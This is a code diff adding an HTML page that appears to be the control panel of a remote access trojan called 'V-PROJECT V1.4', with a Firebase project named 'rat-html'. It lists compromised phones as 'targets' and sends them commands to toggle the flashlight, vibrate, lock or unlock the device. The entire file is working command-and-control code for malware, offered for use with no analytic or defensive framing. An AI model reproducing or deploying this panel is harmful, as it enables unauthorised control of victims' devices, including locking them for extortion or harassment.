@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>V-PROJECT DASHBOARD</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+    <style>
+        body { background: #050505; color: #0f0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; padding: 20px; }
+        .card { border: 1px solid #0f0; padding: 15px; margin-bottom: 10px; border-radius: 8px; background: rgba(0,255,0,0.05); }
+        .btn-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 10px; }
+        button { padding: 10px; border: 1px solid #0f0; background: transparent; color: #0f0; cursor: pointer; border-radius: 4px; font-weight: bold; }
+        button:hover { background: #0f0; color: #000; }
+        .status { font-size: 12px; color: #888; }
+        .device-name { font-size: 18px; font-weight: bold; color: #fff; text-shadow: 0 0 5px #0f0; }
+    </style>
+</head>
+<body>
+    <h2 style="text-align:center;">V-PROJECT V1.4 - REMOTE CONTROL</h2>
+    <hr color="#0f0">
+    <div id="target-list"> Tunggu Target Online... </div>
+
+    <script>
+        // === PASTE CONFIG FIREBASE LO DI SINI ===
+        const firebaseConfig = {
+            apiKey: "AIza...",
+            authDomain: "rat-html.firebaseapp.com",
+            databaseURL: "https://rat-html-default-rtdb.asia-southeast1.firebasedatabase.app",
+            projectId: "rat-html",
+            storageBucket: "rat-html.appspot.com",
+            messagingSenderId: "12345",
+            appId: "1:123:web:abc"
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        // Ambil Data Target Realtime
+        db.ref('targets').on('value', (snap) => {
+            const list = document.getElementById('target-list');
+            list.innerHTML = "";
+            snap.forEach((child) => {
+                const data = child.val();
+                list.innerHTML += `
+                    <div class="card">
+                        <div class="device-name">${data.nama_hp || "UNKNOWN DEVICE"}</div>
+                        <div class="status">ID: ${data.id} | Status: ${data.status}</div>
+                        <div class="btn-grid">
+                            <button onclick="send('${data.id}', 'flash', 'on')">FLASH ON</button>
+                            <button onclick="send('${data.id}', 'flash', 'off')">FLASH OFF</button>
+                            <button onclick="send('${data.id}', 'vibrate')">VIBRATE</button>
+                            <button onclick="send('${data.id}', 'lock')">LOCK DEVICE</button>
+                            <button onclick="send('${data.id}', 'unlock')" style="border-color: #fff; color: #fff;">UNLOCK</button>
+                        </div>
+                    </div>
+                `;
+            });
+        });
+
+        function send(id, type, act = "") {
+            db.ref('commands/' + id).set({
+                type: type,
+                action: act,
+                time: Date.now()
+            });
+            console.log("Command Sent: " + type + " to " + id);
+        }
+    </script>
+</body>
+</html>
